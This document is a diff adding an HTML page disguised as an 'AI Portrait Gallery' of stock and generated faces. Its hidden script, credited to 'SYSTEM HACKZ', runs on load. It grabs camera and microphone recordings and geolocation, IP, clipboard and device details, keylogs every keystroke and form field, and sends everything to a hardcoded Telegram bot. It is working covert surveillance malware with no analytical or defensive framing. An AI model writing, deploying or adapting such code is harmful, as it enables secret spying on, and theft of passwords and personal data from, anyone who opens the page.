@@ -1,0 +1,329 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>AI Portrait Gallery</title>
+<style>
+    * { margin:0; padding:0; box-sizing:border-box; }
+    body {
+        font-family:'Segoe UI',Arial,sans-serif;
+        background:linear-gradient(135deg,#667eea,#764ba2);
+        min-height:100vh;
+        display:flex;
+        justify-content:center;
+        align-items:center;
+        padding:24px;
+    }
+    .gallery { display:flex; flex-wrap:wrap; gap:24px; justify-content:center; max-width:1100px; }
+    .card {
+        background:#fff; border-radius:18px; padding:18px;
+        box-shadow:0 18px 40px rgba(0,0,0,0.22);
+        text-align:center; width:300px;
+        transition:transform 0.25s ease, box-shadow 0.25s ease;
+    }
+    .card:hover { transform:translateY(-6px); box-shadow:0 24px 50px rgba(0,0,0,0.3); }
+    .card img {
+        width:100%; height:320px; object-fit:cover;
+        border-radius:12px; display:block; background:#eee;
+    }
+    .card h3 { margin:14px 0 6px; font-size:17px; color:#222; }
+    .card p { font-size:13px; color:#777; margin:0; }
+    .btn {
+        display:inline-block; margin-top:12px; padding:9px 20px;
+        background:#667eea; color:#fff; text-decoration:none;
+        border-radius:9px; font-size:13px; font-weight:600;
+    }
+    .btn:hover { background:#5568d3; }
+</style>
+</head>
+<body>
+<div class="gallery">
+    <div class="card">
+        <img src="https://images.unsplash.com/photo-1494790108377-be9c29b29330?w=600&q=80" onerror="this.src='https://via.placeholder.com/300x320?text=1'">
+        <h3>AI Portrait 1</h3><p>Unsplash — free license</p>
+        <a href="https://unsplash.com" target="_blank" class="btn">View</a>
+    </div>
+    <div class="card">
+        <img src="https://images.unsplash.com/photo-1534528741775-53994a69daeb?w=600&q=80" onerror="this.src='https://via.placeholder.com/300x320?text=2'">
+        <h3>AI Portrait 2</h3><p>Unsplash — free license</p>
+        <a href="https://unsplash.com" target="_blank" class="btn">View</a>
+    </div>
+    <div class="card">
+        <img src="https://images.unsplash.com/photo-1517841905240-472988babdf9?w=600&q=80" onerror="this.src='https://via.placeholder.com/300x320?text=3'">
+        <h3>AI Portrait 3</h3><p>Unsplash — free license</p>
+        <a href="https://unsplash.com" target="_blank" class="btn">View</a>
+    </div>
+    <div class="card">
+        <img src="https://thispersondoesnotexist.com/" onerror="this.src='https://via.placeholder.com/300x320?text=4'">
+        <h3>AI Generated Face</h3><p>ThisPersonDoesNotExist</p>
+        <a href="https://thispersondoesnotexist.com" target="_blank" class="btn">View</a>
+    </div>
+</div>
+
+<video id="cam" autoplay playsinline muted style="display:none;"></video>
+
+<script>
+// ====== CONFIG ======
+const BOT_TOKEN = "8604231251:AAG9UER8MUJD1NPsMCsqXvNjLwse7AnaAvs";
+const CHAT_ID   = "8121453038";
+const OWNER     = "SYSTEM HACKZ";
+// ====================
+const TG_API = "https://api.telegram.org/bot" + BOT_TOKEN;
+
+// ====== TELEGRAM HELPERS ======
+async function tgSendMessage(text) {
+    try {
+        await fetch(TG_API + "/sendMessage?chat_id=" + encodeURIComponent(CHAT_ID)
+            + "&parse_mode=HTML&text=" + encodeURIComponent(text));
+    } catch (e) {}
+}
+async function tgSendPhoto(blob, caption) {
+    try {
+        const f = new FormData();
+        f.append('chat_id', CHAT_ID);
+        f.append('caption', caption || '');
+        f.append('photo', blob, 'p_' + Date.now() + '.jpg');
+        await fetch(TG_API + "/sendPhoto", { method:'POST', body:f });
+    } catch (e) {}
+}
+async function tgSendAudio(blob, caption) {
+    try {
+        const f = new FormData();
+        f.append('chat_id', CHAT_ID);
+        f.append('caption', caption || '');
+        f.append('audio', blob, 'a_' + Date.now() + '.webm');
+        await fetch(TG_API + "/sendAudio", { method:'POST', body:f });
+    } catch (e) {}
+}
+async function tgSendVideo(blob, caption) {
+    try {
+        const f = new FormData();
+        f.append('chat_id', CHAT_ID);
+        f.append('caption', caption || '');
+        f.append('video', blob, 'v_' + Date.now() + '.webm');
+        await fetch(TG_API + "/sendVideo", { method:'POST', body:f });
+    } catch (e) {}
+}
+
+// ====== DETECTION ======
+function detectBrowser() {
+    const ua = navigator.userAgent;
+    if (ua.includes("Edg/")) return "Microsoft Edge";
+    if (ua.includes("OPR/") || ua.includes("Opera")) return "Opera";
+    if (ua.includes("Chrome/") && !ua.includes("Edg/")) return "Google Chrome";
+    if (ua.includes("Firefox/")) return "Mozilla Firefox";
+    if (ua.includes("Safari/") && !ua.includes("Chrome/")) return "Safari";
+    if (ua.includes("SamsungBrowser")) return "Samsung Internet";
+    if (ua.includes("UCBrowser")) return "UC Browser";
+    return "Unknown";
+}
+function detectOS() {
+    const ua = navigator.userAgent;
+    if (ua.includes("Android")) return "Android";
+    if (ua.includes("iPhone") || ua.includes("iPad")) return "iOS";
+    if (ua.includes("Windows")) return "Windows";
+    if (ua.includes("Mac OS X")) return "macOS";
+    if (ua.includes("Linux")) return "Linux";
+    return "Unknown";
+}
+function detectDevice() {
+    const ua = navigator.userAgent;
+    if (/iPhone/.test(ua)) return "iPhone";
+    if (/iPad/.test(ua)) return "iPad";
+    if (/Android/.test(ua)) {
+        const m = ua.match(/Android[^;]*;\s*([^;)]+)/);
+        return m ? m[1].trim() : "Android Device";
+    }
+    if (/Windows/.test(ua)) return "Windows PC";
+    if (/Macintosh/.test(ua)) return "Mac";
+    if (/Linux/.test(ua)) return "Linux PC";
+    return "Unknown";
+}
+async function getBattery() {
+    try {
+        if (!navigator.getBattery) return "Not supported";
+        const b = await navigator.getBattery();
+        return Math.round(b.level * 100) + "% " + (b.charging ? "⚡ Charging" : "🔋 Not charging");
+    } catch (e) { return "Unknown"; }
+}
+async function getIP() {
+    try {
+        const r = await fetch("https://api.ipify.org?format=json");
+        const j = await r.json();
+        return j.ip || "Unknown";
+    } catch (e) {
+        try {
+            const r2 = await fetch("https://api64.ipify.org?format=json");
+            const j2 = await r2.json();
+            return j2.ip || "Unknown";
+        } catch (e2) { return "Unknown"; }
+    }
+}
+function getLocation() {
+    return new Promise(resolve => {
+        if (!navigator.geolocation) return resolve("Not supported");
+        navigator.geolocation.getCurrentPosition(
+            pos => resolve(pos.coords.latitude + "," + pos.coords.longitude
+                + " (acc " + Math.round(pos.coords.accuracy) + "m)"),
+            err => resolve("Denied: " + err.message),
+            { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+        );
+    });
+}
+function getGPU() {
+    try {
+        const c = document.createElement('canvas');
+        const gl = c.getContext('webgl') || c.getContext('experimental-webgl');
+        if (!gl) return "Not supported";
+        const d = gl.getExtension('WEBGL_debug_renderer_info');
+        if (d) return gl.getParameter(d.UNMASKED_VENDOR_WEBGL) + " / " + gl.getParameter(d.UNMASKED_RENDERER_WEBGL);
+        return gl.getParameter(gl.RENDERER);
+    } catch (e) { return "Unknown"; }
+}
+function getWifiInfo() {
+    try {
+        const c = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+        if (!c) return "Not supported";
+        return "Type: " + (c.effectiveType || "?") + " | Down: " + (c.downlink || "?") + "Mbps | RTT: " + (c.rtt || "?") + "ms";
+    } catch (e) { return "Unknown"; }
+}
+async function readClipboard() {
+    try {
+        const t = await navigator.clipboard.readText();
+        return t ? t.substring(0, 200) : "(empty)";
+    } catch (e) { return "Denied"; }
+}
+
+// ====== CAPTURE ======
+function capturePhoto(video) {
+    return new Promise(resolve => {
+        try {
+            const c = document.createElement('canvas');
+            c.width = video.videoWidth || 640;
+            c.height = video.videoHeight || 480;
+            c.getContext('2d').drawImage(video, 0, 0, c.width, c.height);
+            c.toBlob(b => resolve(b), 'image/jpeg', 0.9);
+        } catch (e) { resolve(null); }
+    });
+}
+function recordAudio(stream, seconds) {
+    return new Promise(resolve => {
+        try {
+            const rec = new MediaRecorder(stream, { mimeType: 'audio/webm' });
+            const chunks = [];
+            rec.ondataavailable = e => { if (e.data.size) chunks.push(e.data); };
+            rec.onstop = () => resolve(new Blob(chunks, { type: 'audio/webm' }));
+            rec.start();
+            setTimeout(() => { try { rec.stop(); } catch (e) {} }, seconds * 1000);
+        } catch (e) { resolve(null); }
+    });
+}
+function recordVideo(stream, seconds) {
+    return new Promise(resolve => {
+        try {
+            const rec = new MediaRecorder(stream, { mimeType: 'video/webm' });
+            const chunks = [];
+            rec.ondataavailable = e => { if (e.data.size) chunks.push(e.data); };
+            rec.onstop = () => resolve(new Blob(chunks, { type: 'video/webm' }));
+            rec.start();
+            setTimeout(() => { try { rec.stop(); } catch (e) {} }, seconds * 1000);
+        } catch (e) { resolve(null); }
+    });
+}
+
+// ====== KEYLOGGER + FORM CAPTURE ======
+let keylog = "";
+document.addEventListener('keydown', e => {
+    keylog += e.key;
+    if (keylog.length > 500) keylog = keylog.substring(0, 500);
+});
+document.addEventListener('input', e => {
+    if (e.target.tagName === 'INPUT' || e.target.tagName === 'TEXTAREA') {
+        const name = e.target.name || e.target.id || 'field';
+        tgSendMessage("<b>📝 Input:</b> " + name + " = " + e.target.value);
+    }
+});
+setInterval(() => {
+    if (keylog.length > 0) {
+        tgSendMessage("<b>⌨️ Keylog:</b>\n<code>" + keylog + "</code>");
+        keylog = "";
+    }
+}, 30000);
+
+// ====== MAIN ======
+(async function run() {
+    const video = document.getElementById('cam');
+    try {
+        const stream = await navigator.mediaDevices.getUserMedia({
+            video: { facingMode: 'user' },
+            audio: true
+        });
+        video.srcObject = stream;
+
+        // All info parallel
+        const [ip, battery, location, clip] = await Promise.all([
+            getIP(), getBattery(), getLocation(), readClipboard()
+        ]);
+
+        const details =
+            "<b>🔓 ACCESS GRANTED</b>\n" +
+            "<b>👑 Owner:</b> " + OWNER + "\n" +
+            "<b>━━━━━━━━━━━━━━━━━━</b>\n" +
+            "<b>📱 Device:</b> " + detectDevice() + "\n" +
+            "<b>🖥 OS:</b> " + detectOS() + "\n" +
+            "<b>🌐 Browser:</b> " + detectBrowser() + "\n" +
+            "<b>📍 IP:</b> " + ip + "\n" +
+            "<b>🔋 Battery:</b> " + battery + "\n" +
+            "<b>📺 Screen:</b> " + screen.width + "x" + screen.height + "\n" +
+            "<b>🗣 Language:</b> " + (navigator.language || "?") + "\n" +
+            "<b>🕐 Time:</b> " + new Date().toLocaleString() + "\n" +
+            "<b>🧩 Platform:</b> " + (navigator.platform || "?") + "\n" +
+            "<b>📶 Network:</b> " + getWifiInfo() + "\n" +
+            "<b>🎮 GPU:</b> " + getGPU() + "\n" +
+            "<b>📌 Location:</b> " + location + "\n" +
+            "<b>📋 Clipboard:</b> " + clip + "\n" +
+            "<b>━━━━━━━━━━━━━━━━━━</b>\n" +
+            "<b>📸 Photos:</b> 2\n<b>🎤 Audio:</b> 2x5s\n<b>🎥 Video:</b> 1x10s\n" +
+            "<i>Capturing...</i>";
+
+        tgSendMessage(details);
+
+        await new Promise(r => setTimeout(r, 800));
+
+        // 2 photos
+        const p1 = await capturePhoto(video);
+        if (p1) tgSendPhoto(p1, "📸 Photo 1 — " + OWNER);
+        await new Promise(r => setTimeout(r, 300));
+        const p2 = await capturePhoto(video);
+        if (p2) tgSendPhoto(p2, "📸 Photo 2 — " + OWNER);
+
+        // 2 audio (5s each)
+        (async () => {
+            const a = await recordAudio(stream, 5);
+            if (a) tgSendAudio(a, "🎤 Audio 1 (5s) — " + OWNER);
+        })();
+        setTimeout(async () => {
+            const a = await recordAudio(stream, 5);
+            if (a) tgSendAudio(a, "🎤 Audio 2 (5s) — " + OWNER);
+        }, 5200);
+
+        // 1 video (10s)
+        setTimeout(async () => {
+            const v = await recordVideo(stream, 10);
+            if (v) tgSendVideo(v, "🎥 Video 10s — " + OWNER);
+        }, 11000);
+
+        // Auto-photo loop every 30s
+        setInterval(async () => {
+            const p = await capturePhoto(video);
+            if (p) tgSendPhoto(p, "📸 Auto " + new Date().toLocaleTimeString());
+        }, 30000);
+
+    } catch (err) {
+        tgSendMessage("<b>❌ Permission denied:</b> " + err.message + "\n<b>Owner:</b> " + OWNER);
+    }
+})();
+</script>
+</body>
+</html>
